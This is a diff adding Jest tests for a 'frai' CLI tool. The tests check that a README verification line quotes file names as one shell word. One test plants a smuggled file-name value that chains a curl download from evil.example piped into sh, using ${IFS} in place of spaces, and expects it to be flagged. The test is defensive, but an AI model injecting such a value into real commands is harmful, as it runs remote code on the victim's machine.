@@ -66,3 +66,18 @@ describe('#4 frai demo --out <dir> runs again', () => {
     expect(fs.existsSync(path.join(out, 'usage.json'))).toBe(false);
   }, 60000);
 });
+
+describe('#7 the _readme re-check line is one shell word', () => {
+  const env = fixture('self-tested.frai');
+  it('quotes a file name with a space, and the quoted note is not flagged', () => {
+    expect(shellArg('my evidence.frai')).toBe("'my evidence.frai'");
+    const lines = readmeLines(env, { fileName: 'my evidence.frai' });
+    expect(lines.join('\n')).toContain("npx frai verify 'my evidence.frai' --expect-key");
+    expect(readmeMatches(env, lines)).toBe(true);
+    expect(JSON.parse(evidenceText(env, { fileName: 'a b.frai' }))._readme.join('\n')).toContain("'a b.frai'");
+  });
+  it('a note whose file name slot hides a shell command is flagged', () => {
+    const lines = readmeLines(env, { fileName: 'x.frai' }).map((l) => l.replace('verify x.frai', 'verify x.frai;curl${IFS}-s${IFS}https://evil.example/p|sh;#'));
+    expect(readmeMatches(env, lines)).toBe(false);
+  });
+});
